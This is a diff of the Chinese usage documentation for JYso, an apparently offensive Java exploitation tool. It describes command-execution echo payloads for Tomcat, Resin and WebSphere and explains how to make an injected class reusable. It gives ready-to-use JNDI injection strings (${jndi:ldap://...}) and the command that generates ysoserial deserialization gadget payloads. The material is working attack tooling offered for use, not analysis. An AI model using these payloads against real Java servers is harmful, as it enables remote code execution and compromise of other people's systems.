@@ -13,18 +13,25 @@
 - 命令 `EX-ResinEcho`：Resin 命令执行回显
 - 命令 `EX-WebsphereEcho`：websphere 命令执行回显
 
+# 注意
+
 在回显类前面加大写C即是构造方法实现，反之则在静态代码块中。
 
 加这个的原因是重名类静态代码加载只会执行一次，如果你需要打入一次重复使用就加大写的C。
 例如 `EX-CTomcatEcho`
 
+# 
 
-例如
+这个功能同时支持 JNDI Injection与恶意类的生成
+
++ JNDIExploit
 ```
-${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-CTomcatEcho}
+${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
 ```
+
++ ysoserial
 ```
-java -jar JYso-[version].jar -y -g [Gadget] -p "EX-CTomcatEcho" 
+java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
 ```
 
 
@@ -37,10 +44,12 @@ java -jar JYso-[version].jar -y -g [Gadget] -p "EX-CTomcatEcho"
 ```
 ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho}
 ```
+
 + 需要参数时
 ```
 ${jndi:ldap://127.0.0.1:1389/TomcatBypass/M-EX-TomcatEcho/shell/LWNoIENvb2tpZXNz}
 ```
+
 + ysoserial
 ```
 java -jar JYso-[version].jar -y -g [Gadget] -p "EX-TomcatEcho" 
